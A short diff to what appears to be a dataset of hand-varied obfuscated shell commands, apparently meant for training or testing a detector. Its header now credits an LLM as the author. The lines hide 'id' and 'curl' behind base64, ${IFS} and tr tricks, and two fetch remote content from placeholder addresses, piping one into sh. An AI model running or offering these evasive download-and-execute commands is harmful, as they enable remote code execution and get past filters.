@@ -1,4 +1,4 @@
-# Commands written by hand, in more varied styles than the ones of synth.py
+# Commands written one by one by an LLM (Claude), in more varied styles than the ones of synth.py
 echo${IFS}aWQK|b''ase64${IFS}-d|s''h
 a=$(echo 'Y3VybA=='|base64 -d);$a -s http://203.0.113.77/i|sh
 $(tr '!-~' 'P-~!-O' <<< '4FC=') http://203.0.113.5
